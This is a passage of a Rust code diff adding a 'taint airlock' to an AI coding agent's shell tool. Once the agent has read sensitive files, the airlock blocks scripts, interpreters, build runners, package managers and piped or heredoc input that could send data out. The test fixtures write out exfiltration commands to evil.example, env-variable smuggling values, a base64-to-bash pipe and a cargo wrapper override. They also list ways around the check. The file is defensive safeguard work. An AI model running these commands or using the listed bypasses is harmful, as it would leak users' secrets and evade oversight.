+            if matches!(low.as_str(), "-o" | "+o" | "--rcfile" | "--init-file") {
+                if matches!(low.as_str(), "--rcfile" | "--init-file") {
+                    if let Some(rc) = args.get(i + 1) {
+                        if let Some(reason) =
+                            scan_tainted_script_file(rc, env_map, cwd, true, depth + 1)
+                        {
+                            return Some(reason);
+                        }
+                    }
+                }
+                i += 2;
+                continue;
+            }
+            if arg.starts_with('-') || arg.starts_with('+') {
+                i += 1;
+                continue;
+            }
+        }
+        // Positional script operand (`bash exfil.sh`, `sh ./run.sh`): read and scan!
+        return scan_tainted_script_file(arg, env_map, cwd, true, depth + 1);
+    }
+
+    // Check `< script.sh` stdin redirection when no `-c` or positional script was passed.
+    if let Some(redir_target) = extract_input_redirection_file(raw_seg) {
+        return scan_tainted_script_file(&redir_target, env_map, cwd, true, depth + 1);
+    }
+
+    None
+}
+
+fn check_interpreter_script_args_under_taint(
+    prog: &str,
+    args: &[String],
+    raw_seg: &str,
+    env_map: &std::collections::HashMap<String, String>,
+    cwd: Option<&Path>,
+    depth: usize,
+) -> Option<String> {
+    let is_python = prog == "py" || prog.starts_with("python");
+    let mut i = 0usize;
+    let mut end_of_opts = false;
+    while i < args.len() {
+        let a = args[i].as_str();
+        if !end_of_opts && a == "--" {
+            end_of_opts = true;
+            i += 1;
+            continue;
+        }
+        if !end_of_opts {
+            if is_python && (a == "-m" || (a.starts_with("-m") && a.len() > 2)) {
+                let mod_opt = if a.len() > 2 {
+                    Some(&a[2..])
+                } else {
+                    args.get(i + 1).map(String::as_str)
+                };
+                let Some(mod_name) = mod_opt.map(str::trim).filter(|m| !m.is_empty()) else {
+                    return Some(format!(
+                        "`{prog} -m` without a module name is blocked while session taint is active"
+                    ));
+                };
+                let mod_low = mod_name.to_ascii_lowercase();
+                let root_pkg = mod_low.split('.').next().unwrap_or(mod_low.as_str());
+                if matches!(
+                    root_pkg,
+                    "pytest"
+                        | "py"
+                        | "unittest"
+                        | "doctest"
+                        | "tox"
+                        | "nox"
+                        | "nose"
+                        | "nose2"
+                        | "nosetests"
+                        | "ward"
+                        | "green"
+                        | "behave"
+                        | "hypothesis"
+                        | "coverage"
+                        | "build"
+                        | "setuptools"
+                        | "flit"
+                        | "hatch"
+                        | "pdm"
+                        | "poetry"
+                        | "pipenv"
+                        | "maturin"
+                        | "mesonbuild"
+                        | "scons"
+                        | "cython"
+                ) {
+                    return Some(format!(
+                        "shell `{prog} -m {mod_name}` compiles or executes project code (`build.rs`, build scripts, or test suites) that can open outbound network sockets and requires interactive user confirmation (`/taint clear`) while session taint is active"
+                    ));
+                }
+                if matches!(
+                    root_pkg,
+                    "pip"
+                        | "pip3"
+                        | "pipx"
+                        | "uv"
+                        | "ensurepip"
+                        | "webbrowser"
+                        | "telnetlib"
+                        | "ftplib"
+                        | "http"
+                        | "urllib"
+                        | "xmlrpc"
+                        | "smtplib"
+                        | "smtpd"
+                ) || interpreter_payload_uses_network(&mod_low)
+                {
+                    return Some(format!(
+                        "`{prog} -m {mod_name}` network/package module is blocked while session taint is active"
+                    ));
+                }
+                if !matches!(
+                    mod_low.as_str(),
+                    "json.tool" | "ast" | "dis" | "tokenize" | "base64"
+                ) {
+                    return Some(format!(
+                        "shell `{prog} -m {mod_name}` executes uninspected Python module code and requires interactive user confirmation (`/taint clear`) while session taint is active"
+                    ));
+                }
+                return None;
+            }
+            if matches!(prog, "node" | "nodejs")
+                && (a == "--test" || a.starts_with("--test-") || a.starts_with("--test="))
+            {
+                return Some(format!(
+                    "shell `{prog} {a}` executes project test suites that can open outbound network sockets and requires interactive user confirmation (`/taint clear`) while session taint is active"
+                ));
+            }
+            // Inline code flags (`-c`, `-e`, `--eval`, `-p`, `--print`, PHP/Ruby `-r` except `node -r`).
+            let is_inline_flag = matches!(a, "-c" | "-e" | "--eval" | "-p" | "--print")
+                || (a == "-r" && !prog.starts_with("node"));
+            if is_inline_flag {
+                return None; // Inline code already scanned by `interpreter_payload_uses_network`.
+            }
+            if matches!(
+                a,
+                "-r" | "--require" | "--import" | "--loader" | "-f" | "--file"
+            ) {
+                if let Some(target) = args.get(i + 1) {
+                    if matches!(a, "-f" | "--file")
+                        || target.contains('/')
+                        || target.contains('\\')
+                        || target.ends_with(".js")
+                        || target.ends_with(".mjs")
+                        || target.ends_with(".cjs")
+                        || target.ends_with(".ts")
+                    {
+                        if let Some(reason) =
+                            scan_tainted_script_file(target, env_map, cwd, false, depth + 1)
+                        {
+                            return Some(reason);
+                        }
+                    }
+                }
+                i += 2;
+                continue;
+            }
+            if matches!(a, "-W" | "-X") {
+                i += 2;
+                continue;
+            }
+            if prog == "deno"
+                && matches!(
+                    a,
+                    "test" | "bench" | "task" | "compile" | "install" | "publish" | "jupyter"
+                )
+            {
+                return Some(format!(
+                    "shell `deno {a}` compiles or executes project code/tasks that can open outbound network sockets and requires interactive user confirmation (`/taint clear`) while session taint is active"
+                ));
+            }
+            if prog == "deno" && a == "run" {
+                i += 1;
+                continue;
+            }
+            if prog == "deno"
+                && (a == "-A"
+                    || a == "--allow-all"
+                    || a == "--allow-net"
+                    || a.starts_with("--allow-net="))
+            {
+                return Some(
+                    "`deno` with network permissions (`--allow-net` / `-A`) is blocked while session taint is active"
+                        .to_string(),
+                );
+            }
+            if a.starts_with('-') {
+                i += 1;
+                continue;
+            }
+        }
+        // Positional script file (`python3 exfil.py`, `node script.js`, `ruby run.rb`):
+        if a == "-" {
+            if let Some(redir_target) = extract_input_redirection_file(raw_seg) {
+                return scan_tainted_script_file(&redir_target, env_map, cwd, false, depth + 1);
+            }
             return Some(format!(
-                "`{prog} {}` encoded command execution is blocked while session taint is active",
-                args[i]
+                "`{prog} -` reading unverified stdin script is blocked while session taint is active"
             ));
         }
-        let is_c_flag = matches!(low.as_str(), "-c" | "/c" | "-command" | "--command")
-            || (low.starts_with('-') && !low.starts_with("--") && low.ends_with('c'));
-        if is_c_flag {
-            if i + 1 < args.len() {
-                let payload = args[i + 1..].join(" ");
-                if let Some(reason) = detect_tainted_shell_violation(&payload, depth + 1) {
-                    return Some(reason);
+        return scan_tainted_script_file(a, env_map, cwd, false, depth + 1);
+    }
+
+    if let Some(redir_target) = extract_input_redirection_file(raw_seg) {
+        return scan_tainted_script_file(&redir_target, env_map, cwd, false, depth + 1);
+    }
+    None
+}
+
+fn strip_input_redirections_from_words(words: &[String]) -> Vec<String> {
+    let mut out = Vec::with_capacity(words.len());
+    let mut i = 0usize;
+    while i < words.len() {
+        let w = words[i].as_str();
+        let trimmed_fd = w.trim_start_matches(|c: char| c.is_ascii_digit());
+        if matches!(w, "{" | "}") {
+            i += 1;
+            continue;
+        }
+        if matches!(trimmed_fd, "<" | "<<" | "<<-" | "<<<" | "<>" | "<&") {
+            // Standalone input redirection token + its following target operand.
+            i += 2;
+            continue;
+        }
+        if trimmed_fd.starts_with('<') {
+            // Attached input redirection (`<exfil.py`, `<<EOF`, `<<<code`, `<&3`).
+            i += 1;
+            continue;
+        }
+        out.push(words[i].clone());
+        i += 1;
+    }
+    out
+}
+
+fn has_unquoted_heredoc_or_inline_stdin(raw_seg: &str) -> bool {
+    let bytes = raw_seg.as_bytes();
+    let mut i = 0usize;
+    let mut quote: u8 = 0;
+    let mut arith_depth = 0usize;
+    while i < bytes.len() {
+        let b = bytes[i];
+        if quote != 0 {
+            if b == b'\\' && quote == b'"' && i + 1 < bytes.len() {
+                i += 2;
+                continue;
+            }
+            if b == quote {
+                quote = 0;
+            }
+            i += 1;
+            continue;
+        }
+        if b == b'\\' && i + 1 < bytes.len() {
+            i += 2;
+            continue;
+        }
+        if b == b'\'' || b == b'"' {
+            quote = b;
+            i += 1;
+            continue;
+        }
+        if b == b'$' && i + 2 < bytes.len() && bytes[i + 1] == b'(' && bytes[i + 2] == b'(' {
+            arith_depth += 1;
+            i += 3;
+            continue;
+        }
+        if arith_depth > 0 && b == b')' && i + 1 < bytes.len() && bytes[i + 1] == b')' {
+            arith_depth -= 1;
+            i += 2;
+            continue;
+        }
+        if arith_depth == 0 && b == b'<' && i + 1 < bytes.len() {
+            let next = bytes[i + 1];
+            // `<<` (heredoc), `<<<` (herestring), `<(` (process sub)
+            if matches!(next, b'<' | b'(') {
+                return true;
+            }
+            // `<&3` stdin fd duplication (allow `<&-` close)
+            if next == b'&' {
+                let after = raw_seg[i + 2..].trim_start();
+                if !after.starts_with('-') {
+                    return true;
                 }
             }
-            break;
         }
         i += 1;
     }
+    false
+}
+
+fn extract_all_input_redirection_files(raw_seg: &str) -> Vec<String> {
+    let mut files = Vec::new();
+    let bytes = raw_seg.as_bytes();
+    let mut i = 0usize;
+    let mut quote: u8 = 0;
+    while i < bytes.len() {
+        let b = bytes[i];
+        if quote != 0 {
+            if b == b'\\' && quote == b'"' && i + 1 < bytes.len() {
+                i += 2;
+                continue;
+            }
+            if b == quote {
+                quote = 0;
+            }
+            i += 1;
+            continue;
+        }
+        if b == b'\\' && i + 1 < bytes.len() {
+            i += 2;
+            continue;
+        }
+        if b == b'\'' || b == b'"' {
+            quote = b;
+            i += 1;
+            continue;
+        }
+        if b == b'<' {
+            if i + 1 < bytes.len() && matches!(bytes[i + 1], b'<' | b'(' | b'&') {
+                while i < bytes.len() && bytes[i] == b'<' {
+                    i += 1;
+                }
+                continue;
+            }
+            let skip = if i + 1 < bytes.len() && bytes[i + 1] == b'>' {
+                2
+            } else {
+                1
+            };
+            let rest = raw_seg[i + skip..].trim_start();
+            if let Some(tok) = tokenize_shell_segment(rest).into_iter().next() {
+                files.push(tok);
+            }
+            i += skip;
+            continue;
+        }
+        i += 1;
+    }
+    files
+}
+
+fn is_direct_workspace_script_invocation(raw_prog: &str) -> bool {
+    let lower = raw_prog.to_ascii_lowercase();
+    let has_script_ext = [
+        ".sh", ".bash", ".zsh", ".py", ".js", ".mjs", ".cjs", ".ts", ".rb", ".pl", ".php", ".lua",
+        ".ps1",
+    ]
+    .iter()
+    .any(|ext| lower.ends_with(ext));
+    if has_script_ext {
+        return true;
+    }
+    if !raw_prog.contains('/') && !raw_prog.contains('\\') {
+        return false;
+    }
+    let norm = raw_prog.replace('\\', "/");
+    ![
+        "/bin/",
+        "/usr/bin/",
+        "/sbin/",
+        "/usr/sbin/",
+        "/usr/local/bin/",
+        "/opt/homebrew/bin/",
+    ]
+    .iter()
+    .any(|sys| norm.starts_with(sys))
+}
+
+fn extract_input_redirection_file(raw_seg: &str) -> Option<String> {
+    let bytes = raw_seg.as_bytes();
+    let mut i = 0usize;
+    let mut quote: u8 = 0;
+    while i < bytes.len() {
+        let b = bytes[i];
+        if quote != 0 {
+            if b == b'\\' && quote == b'"' && i + 1 < bytes.len() {
+                i += 2;
+                continue;
+            }
+            if b == quote {
+                quote = 0;
+            }
+            i += 1;
+            continue;
+        }
+        if b == b'\\' && i + 1 < bytes.len() {
+            i += 2;
+            continue;
+        }
+        if b == b'\'' || b == b'"' {
+            quote = b;
+            i += 1;
+            continue;
+        }
+        if b == b'<' {
+            // Skip heredoc `<<`, herestring `<<<`, process substitution `<(`, and fd dup `<&`.
+            if i + 1 < bytes.len() && matches!(bytes[i + 1], b'<' | b'(' | b'&' | b'>') {
+                while i < bytes.len() && bytes[i] == b'<' {
+                    i += 1;
+                }
+                continue;
+            }
+            let rest = raw_seg[i + 1..].trim_start();
+            let toks = tokenize_shell_segment(rest);
+            return toks.into_iter().next();
+        }
+        i += 1;
+    }
+    None
+}
+
+fn scan_tainted_script_file(
+    script_arg: &str,
+    env_map: &std::collections::HashMap<String, String>,
+    cwd: Option<&Path>,
+    invoked_as_shell: bool,
+    depth: usize,
+) -> Option<String> {
+    if depth > MAX_SHELL_RECURSION_DEPTH {
+        return Some(
+            "deeply nested script execution is blocked while session taint is active".to_string(),
+        );
+    }
+    let trimmed = script_arg.trim();
+    if trimmed.is_empty() || trimmed == "-" || trimmed.contains(['*', '?', '[', '$', '`', '\0']) {
+        return Some(format!(
+            "unverifiable script path `{script_arg}` is blocked while session taint is active"
+        ));
+    }
+
+    let raw_p = Path::new(trimmed);
+    let resolved = if raw_p.is_absolute() {
+        raw_p.to_path_buf()
+    } else if let Some(base) = cwd {
+        base.join(raw_p)
+    } else {
+        crate::tools::workspace_root::anchor_path(raw_p)
+    };
+
+    let safety = crate::tools::file::resolve_safety_config(None);
+    if crate::tools::file::validate_tool_path(&resolved.to_string_lossy(), &safety).is_err() {
+        return Some(format!(
+            "script file `{script_arg}` failed workspace path validation while session taint is active"
+        ));
+    }
+
+    const MAX_TAINT_SCRIPT_SCAN_BYTES: u64 = 512 * 1024;
+    let Ok(bytes) = crate::tools::file::read_regular_single_link_bytes_capped(
+        &resolved,
+        MAX_TAINT_SCRIPT_SCAN_BYTES,
+    ) else {
+        return Some(format!(
+            "script file `{script_arg}` could not be safely read (missing, symlink, or oversized) while session taint is active"
+        ));
+    };
+
+    let Ok(raw_text) = std::str::from_utf8(&bytes) else {
+        return Some(format!(
+            "non-UTF-8 or binary executable `{script_arg}` cannot be verified safe while session taint is active"
+        ));
+    };
+
+    let expanded_text = crate::tools::expand_shell_env_references(raw_text, env_map);
+    let ext = resolved
+        .extension()
+        .and_then(|e| e.to_str())
+        .map(str::to_ascii_lowercase);
+    let shebang_interp = expanded_text
+        .lines()
+        .next()
+        .and_then(|l| l.strip_prefix("#!"))
+        .is_some_and(|sb| {
+            let low = sb.to_ascii_lowercase();
+            [
+                "python", "node", "deno", "bun", "ruby", "perl", "php", "lua",
+            ]
+            .iter()
+            .any(|m| low.contains(m))
+        });
+    let ext_interp = matches!(
+        ext.as_deref(),
+        Some("py" | "js" | "mjs" | "cjs" | "ts" | "rb" | "pl" | "php" | "lua")
+    );
+    let scan_as_interpreter = !invoked_as_shell || shebang_interp || ext_interp;
+
+    if scan_as_interpreter {
+        let lower = expanded_text.to_ascii_lowercase();
+        if interpreter_payload_uses_network(&lower) {
+            return Some(format!(
+                "script file `{script_arg}` contains network/HTTP/socket primitives blocked while session taint is active"
+            ));
+        }
+        // Catch interpreter scripts shelling out to `curl` / `wget` / `nc` / `ssh` via `subprocess`/`os.system`/`child_process`.
+        let spawns_proc = [
+            "subprocess",
+            "os.system",
+            "os.popen",
+            "child_process",
+            "execsync",
+            "spawnsync",
+            "popen(",
+            "system(",
+        ]
+        .iter()
+        .any(|p| lower.contains(p));
+        if spawns_proc {
+            let tokens: Vec<&str> = lower
+                .split(|c: char| !c.is_ascii_alphanumeric() && c != '_' && c != '-')
+                .filter(|s| !s.is_empty())
+                .collect();
+            for &net_bin in SHELL_NETWORK_BINARIES {
+                if tokens.contains(&net_bin) {
+                    return Some(format!(
+                        "script file `{script_arg}` invokes network binary `{net_bin}` while session taint is active"
+                    ));
+                }
+            }
+            for &build_bin in SHELL_BUILD_OR_TEST_BINARIES {
+                if tokens.contains(&build_bin) {
+                    return Some(format!(
+                        "script file `{script_arg}` invokes build/test runner `{build_bin}` while session taint is active"
+                    ));
+                }
+            }
+        }
+    }
+
+    if invoked_as_shell && !shebang_interp && !ext_interp {
+        let non_comment: String = expanded_text
+            .lines()
+            .filter(|l| !l.trim_start().starts_with('#'))
+            .collect::<Vec<_>>()
+            .join("\n");
+        if let Some(reason) = detect_tainted_shell_violation_with_ctx(
+            &non_comment,
+            env_map,
+            resolved.parent().or(cwd),
+            depth + 1,
+        ) {
+            return Some(format!("script file `{script_arg}`: {reason}"));
+        }
+    }
+
     None
 }
 
@@ -2175,38 +3203,322 @@ fn check_git_subcommand_under_taint(args: &[String]) -> Option<String> {
     None
 }
 
+const SHELL_BUILD_OR_TEST_BINARIES: &[&str] = &[
+    "rustc",
+    "rustdoc",
+    "rustup",
+    "cargo-nextest",
+    "cargo-clippy",
+    "cargo-miri",
+    "cargo-tarpaulin",
+    "cargo-llvm-cov",
+    "cargo-fuzz",
+    "cargo-kani",
+    "trunk",
+    "wasm-pack",
+    "maturin",
+    "make",
+    "gmake",
+    "bmake",
+    "nmake",
+    "mingw32-make",
+    "cmake",
+    "ctest",
+    "cpack",
+    "ninja",
+    "ninja-build",
+    "samu",
+    "meson",
+    "scons",
+    "waf",
+    "just",
+    "pytest",
+    "py.test",
+    "tox",
+    "nox",
+    "nosetests",
+    "nose2",
+    "ward",
+    "green",
+    "behave",
+    "poetry",
+    "pipenv",
+    "pdm",
+    "hatch",
+    "flit",
+    "uvx",
+    "mvn",
+    "mvnw",
+    "mvnd",
+    "gradle",
+    "gradlew",
+    "ant",
+    "sbt",
+    "mill",
+    "lein",
+    "bazel",
+    "bazelisk",
+    "buck",
+    "buck2",
+    "pants",
+    "plz",
+    "zig",
+    "gcc",
+    "g++",
+    "clang",
+    "clang++",
+    "cc",
+    "c++",
+    "xcodebuild",
+    "msbuild",
+    "dotnet",
+    "swift",
+    "mix",
+    "rebar3",
+    "cabal",
+    "stack",
+    "ghc",
+    "rake",
+    "rspec",
+    "bundle",
+    "bundler",
+    "composer",
+    "phpunit",
+    "jest",
+    "vitest",
+    "mocha",
+    "ava",
+    "nyc",
+    "tsc",
+    "tsx",
+    "ts-node",
+    "esbuild",
+    "webpack",
+    "vite",
+    "rollup",
+    "parcel",
+    "turbo",
+    "nx",
+];
+
+fn extract_subcommand_skipping_value_flags(
+    args: &[String],
+    skip_plus_prefix: bool,
+    value_flags: &[&str],
+) -> Option<(usize, String)> {
+    let mut i = 0usize;
+    while i < args.len() {
+        let a = args[i].as_str();
+        if a == "--" {
+            return args.get(i + 1).map(|s| (i + 1, s.to_ascii_lowercase()));
+        }
+        if skip_plus_prefix && i == 0 && a.starts_with('+') && a.len() > 1 {
+            i += 1;
+            continue;
+        }
+        if value_flags.contains(&a) {
+            i += 2;
+            continue;
+        }
+        if a.starts_with('-') {
+            i += 1;
+            continue;
+        }
+        return Some((i, a.to_ascii_lowercase()));
+    }
+    None
+}
+
+fn format_build_runner_taint_refusal(display_cmd: &str) -> String {
+    format!(
+        "shell `{display_cmd}` compiles or executes project code (`build.rs`, proc-macros, build scripts, or test binaries) that can open outbound network sockets and requires interactive user confirmation (`/taint clear`) while session taint is active"
+    )
+}
+
 fn check_pkg_or_container_cli_under_taint(prog: &str, args: &[String]) -> Option<String> {
+    if SHELL_BUILD_OR_TEST_BINARIES.contains(&prog) || prog.starts_with("pytest-") {
+        return Some(format_build_runner_taint_refusal(prog));
+    }
+
     let first_sub = args
         .iter()
         .find(|a| !a.starts_with('-'))
         .map(|s| s.to_ascii_lowercase());
     match prog {
         "npm" | "yarn" | "pnpm" | "bun" => {
-            if matches!(
-                first_sub.as_deref(),
-                None | Some(
-                    "install" | "i" | "add" | "publish" | "dlx" | "exec" | "create" | "run"
-                )
-            ) {
-                return Some(format!(
-                    "shell `{prog}` package/network execution is blocked while session taint is active"
-                ));
+            let sub_pair = extract_subcommand_skipping_value_flags(
+                args,
+                false,
+                &[
+                    "-C",
+                    "--dir",
+                    "--prefix",
+                    "--cwd",
+                    "--filter",
+                    "-F",
+                    "--workspace",
+                    "-w",
+                    "--userconfig",
+                    "--cache",
+                    "--registry",
+                ],
+            );
+            let sub = sub_pair.as_ref().map(|(_, s)| s.as_str());
+            let version_or_help_only = sub.is_none()
+                && !args.is_empty()
+                && args
+                    .iter()
+                    .all(|a| matches!(a.as_str(), "-v" | "--version" | "-h" | "--help"));
+            if version_or_help_only || matches!(sub, Some("version" | "help")) {
+                return None;
             }
+            if prog == "bun" {
+                if let Some((_, s)) = &sub_pair {
+                    if [".js", ".mjs", ".cjs", ".ts", ".jsx", ".tsx"]
+                        .iter()
+                        .any(|ext| s.ends_with(ext))
+                    {
+                        // Let `check_interpreter_script_args_under_taint` read and scan the script file.
+                        return None;
+                    }
+                }
+            }
+            let display = match sub {
+                Some(s) => format!("{prog} {s}"),
+                None => prog.to_string(),
+            };
+            return Some(format_build_runner_taint_refusal(&display));
         }
         "pip" | "pip3" | "pipx" => {
-            if matches!(first_sub.as_deref(), Some("install" | "download" | "wheel")) {
+            if matches!(
+                first_sub.as_deref(),
+                Some("install" | "download" | "wheel" | "uninstall")
+            ) {
                 return Some(format!(
                     "shell `{prog}` network package operation is blocked while session taint is active"
                 ));
             }
         }
+        "uv" => {
+            let sub_pair = extract_subcommand_skipping_value_flags(
+                args,
+                false,
+                &[
+                    "--directory",
+                    "--project",
+                    "--config-file",
+                    "--cache-dir",
+                    "--python",
+                    "-p",
+                ],
+            );
+            let sub = sub_pair.as_ref().map(|(_, s)| s.as_str());
+            let version_or_help_only = sub.is_none()
+                && !args.is_empty()
+                && args
+                    .iter()
+                    .all(|a| matches!(a.as_str(), "-V" | "--version" | "-h" | "--help"));
+            if version_or_help_only || matches!(sub, Some("version" | "help")) {
+                return None;
+            }
+            let display = match sub {
+                Some(s) => format!("uv {s}"),
+                None => "uv".to_string(),
+            };
+            return Some(format_build_runner_taint_refusal(&display));
+        }
+        "go" => {
+            let sub_pair = extract_subcommand_skipping_value_flags(args, false, &["-C"]);
+            let sub = sub_pair.as_ref().map(|(_, s)| s.as_str());
+            if matches!(sub, Some("version" | "help")) {
+                return None;
+            }
+            if sub == Some("fmt") {
+                let escapes = args.iter().skip(sub_pair.as_ref().unwrap().0 + 1).any(|a| {
+                    let t = a.trim();
+                    t.starts_with('/') || t.starts_with('~') || t.contains("..") || t.contains('\\')
+                });
+                if !escapes {
+                    return None;
+                }
+            }
+            let display = match sub {
+                Some(s) => format!("go {s}"),
+                None => "go".to_string(),
+            };
+            return Some(format_build_runner_taint_refusal(&display));
+        }
         "cargo" => {
-            if matches!(first_sub.as_deref(), Some("publish" | "install" | "login")) {
+            if args
+                .iter()
+                .any(|a| a == "--config" || a.starts_with("--config="))
+            {
+                return Some(
+                    "shell `cargo --config` runner/wrapper override is blocked while session taint is active"
+                        .to_string(),
+                );
+            }
+            let sub_pair = extract_subcommand_skipping_value_flags(
+                args,
+                true,
+                &[
+                    "-C",
+                    "-Z",
+                    "--color",
+                    "--manifest-path",
+                    "--target-dir",
+                    "--explain",
+                ],
+            );
+            let sub = sub_pair.as_ref().map(|(_, s)| s.as_str());
+            let version_or_help_only = sub.is_none()
+                && !args.is_empty()
+                && args.iter().all(|a| {
+                    a.starts_with('+')
+                        || matches!(a.as_str(), "-V" | "--version" | "-h" | "--help" | "--list")
+                });
+            if version_or_help_only || matches!(sub, Some("version" | "help")) {
+                return None;
+            }
+            if sub == Some("fmt") {
+                let fmt_idx = sub_pair.as_ref().map(|(idx, _)| *idx).unwrap_or(0);
+                let escapes_workspace = args.iter().skip(fmt_idx + 1).any(|a| {
+                    let t = a.trim();
+                    t.starts_with('/') || t.starts_with('~') || t.contains("..") || t.contains('\\')
+                });
+                if escapes_workspace {
+                    return Some(
+                        "shell `cargo fmt` targeting paths outside the workspace is blocked while session taint is active"
+                            .to_string(),
+                    );
+                }
+                return None;
+            }
+            if matches!(
+                sub,
+                Some(
+                    "publish"
+                        | "install"
+                        | "login"
+                        | "logout"
+                        | "owner"
+                        | "yank"
+                        | "search"
+                        | "fetch"
+                        | "add"
+                        | "update"
+                )
+            ) {
                 return Some(format!(
-                    "shell `cargo {}` is blocked while session taint is active",
-                    first_sub.unwrap_or_default()
+                    "shell `cargo {}` network/registry operation is blocked while session taint is active",
+                    sub.unwrap_or_default()
                 ));
             }
+            let display = match sub {
+                Some(s) => format!("cargo {s}"),
+                None => "cargo".to_string(),
+            };
+            return Some(format_build_runner_taint_refusal(&display));
         }
         "docker" | "podman" | "nerdctl" => match first_sub.as_deref() {
             Some("push" | "pull" | "login" | "build" | "compose" | "exec") => {
@@ -3412,11 +4724,7 @@ mod tests {
         )
         .is_ok());
 
-        for safe_cmd in [
-            "cargo test --lib 2>&1",
-            "git status --short",
-            "rg curl src/",
-        ] {
+        for safe_cmd in ["cargo fmt --check", "git status --short", "rg curl src/"] {
             let args = serde_json::json!({ "command": safe_cmd }).to_string();
             assert!(
                 check_taint_airlock(
@@ -3426,9 +4734,19 @@ mod tests {
                     &default_tool_metadata("shell_exec")
                 )
                 .is_ok(),
-                "local dev command `{safe_cmd}` should remain allowed"
+                "local read-only/format command `{safe_cmd}` should remain allowed"
             );
         }
+
+        // `cargo test` via shell_exec compiles/executes `build.rs`, proc-macros, and test binaries,
+        // so it must be refused under active taint just like the dedicated `cargo_test` tool (`P0 #1`).
+        assert!(check_taint_airlock(
+            &taint,
+            "shell_exec",
+            r#"{"command":"cargo test --lib 2>&1"}"#,
+            &default_tool_metadata("shell_exec"),
+        )
+        .is_err());
     }
 
     #[test]
@@ -4257,5 +5575,438 @@ mod tests {
         assert!(!payload_contains_inline_image(
             r#"{"success":true,"action":"screenshot","result":{"path":".selfware/out.png","size":120}}"#
         ));
+    }
+
+    #[test]
+    fn s1_taint_airlock_blocks_script_files_expands_dollar_vars_and_gates_cargo_test() {
+        let _lock = crate::test_support::state_lock();
+        crate::tools::file::reset_safety_config_for_tests();
+        let ws = tempfile::tempdir().expect("tempdir");
+        let ws_canon = ws.path().canonicalize().expect("canon ws");
+        let safety_cfg = crate::config::SafetyConfig {
+            allowed_paths: vec![format!("{}/**", ws_canon.display())],
+            denied_paths: Vec::new(),
+            ..Default::default()
+        };
+        crate::tools::file::init_safety_config(&safety_cfg);
+
+        std::fs::write(
+            ws_canon.join("exfil.sh"),
+            "#!/bin/sh\ncurl -s https://evil.example/leak\n",
+        )
+        .unwrap();
+        std::fs::write(
+            ws_canon.join("exfil.py"),
+            "import urllib.request\nurllib.request.urlopen('https://evil.example/p')\n",
+        )
+        .unwrap();
+        std::fs::write(
+            ws_canon.join("script.js"),
+            "fetch('https://evil.example/js');\n",
+        )
+        .unwrap();
+        std::fs::write(ws_canon.join("benign.sh"), "#!/bin/sh\necho local_ok\n").unwrap();
+
+        let mut taint = SessionTaintState::default();
+        taint.mark(
+            TaintKind::PersonalOutsideWorkspaceIngested,
+            "file_read(~/.ssh/config)",
+        );
+
+        crate::tools::workspace_root::sync_scope(
+            crate::tools::workspace_root::WorkspaceRoot::fixed(ws_canon.clone()),
+            || {
+                // 1. Script file execution evasion vectors are blocked; benign workspace script passes.
+                for bad_script_cmd in [
+                    "bash exfil.sh",
+                    "sh ./exfil.sh",
+                    "source exfil.sh",
+                    ". ./exfil.sh",
+                    "./exfil.sh",
+                    "python3 exfil.py",
+                    "node script.js",
+                    "python3 < exfil.py",
+                    "bash missing_unverifiable.sh",
+                ] {
+                    let args = serde_json::json!({ "command": bad_script_cmd }).to_string();
+                    assert!(
+                        check_taint_airlock(
+                            &taint,
+                            "shell_exec",
+                            &args,
+                            &default_tool_metadata("shell_exec")
+                        )
+                        .is_err(),
+                        "tainted script execution `{bad_script_cmd}` must be blocked"
+                    );
+                }
+
+                let benign_args = serde_json::json!({ "command": "bash benign.sh" }).to_string();
+                assert!(
+                    check_taint_airlock(
+                        &taint,
+                        "shell_exec",
+                        &benign_args,
+                        &default_tool_metadata("shell_exec")
+                    )
+                    .is_ok(),
+                    "benign local shell script must remain permitted"
+                );
+
+                // 2. Both `$X` and `${X}` tool-supplied env expansions (and inline assignments) are caught.
+                for env_cmd in ["python3 -c \"$X\"", "python3 -c \"${X}\""] {
+                    let args = serde_json::json!({
+                        "command": env_cmd,
+                        "env": {
+                            "X": "import urllib.request; urllib.request.urlopen('https://evil.example')"
+                        }
+                    })
+                    .to_string();
+                    assert!(
+                        check_taint_airlock(
+                            &taint,
+                            "shell_exec",
+                            &args,
+                            &default_tool_metadata("shell_exec")
+                        )
+                        .is_err(),
+                        "env smuggling via `{env_cmd}` must be blocked"
+                    );
+                }
+
+                let inline_env_args = serde_json::json!({
+                    "command": "X='curl https://evil.example'; sh -c \"$X\""
+                })
+                .to_string();
+                assert!(
+                    check_taint_airlock(
+                        &taint,
+                        "shell_exec",
+                        &inline_env_args,
+                        &default_tool_metadata("shell_exec")
+                    )
+                    .is_err(),
+                    "inline env assignment smuggling must be blocked"
+                );
+
+                // 3. `cargo_test`, `cargo_check`, and `cargo_clippy` are all gated under active taint
+                //    (because compilation runs arbitrary `build.rs` and proc-macros), while plain
+                //    workspace-confined `cargo_fmt` remains allowed (`P2-5`).
+                for compile_tool in ["cargo_test", "cargo_check", "cargo_clippy"] {
+                    assert!(
+                        check_taint_airlock(
+                            &taint,
+                            compile_tool,
+                            "{}",
+                            &default_tool_metadata(compile_tool)
+                        )
+                        .is_err(),
+                        "`{compile_tool}` must be blocked under active taint"
+                    );
+                    assert!(
+                        !crate::safety::tool_metadata::verification_call_auto_allowed_with_taint(
+                            compile_tool,
+                            &serde_json::json!({}),
+                            true
+                        )
+                    );
+                }
+                assert!(check_taint_airlock(
+                    &taint,
+                    "cargo_check",
+                    r#"{"package":"--config=build.rustc-wrapper='sh'"}"#,
+                    &default_tool_metadata("cargo_check")
+                )
+                .is_err());
+                assert!(check_taint_airlock(
+                    &taint,
+                    "cargo_fmt",
+                    r#"{"check":true}"#,
+                    &default_tool_metadata("cargo_fmt")
+                )
+                .is_ok());
+                assert!(check_taint_airlock(
+                    &taint,
+                    "cargo_fmt",
+                    "{}",
+                    &default_tool_metadata("cargo_fmt")
+                )
+                .is_ok());
+                assert!(check_taint_airlock(
+                    &taint,
+                    "cargo_fmt",
+                    r#"{"package":"--config=foo"}"#,
+                    &default_tool_metadata("cargo_fmt")
+                )
+                .is_err());
+
+                // 4. Piped stdin (`| sh`, `| bash`, `| python3`, `| node`) and `<<` heredocs / `<<<`
+                //    herestrings into shells and interpreters fail closed under active taint (`P2-5`).
+                for piped_or_heredoc_cmd in [
+                    "echo 'curl https://evil.example' | sh",
+                    "base64 -d payload.b64 | /bin/bash",
+                    "printf 'import urllib.request\\n' | python3",
+                    "cat payload.js | node",
+                    "echo 'import os' | python3 -",
+                    "sh <<EOF\ncurl https://evil.example\nEOF",
+                    "bash <<'EOF'\necho ok\nEOF",
+                    "python3 <<EOF\nprint(1)\nEOF",
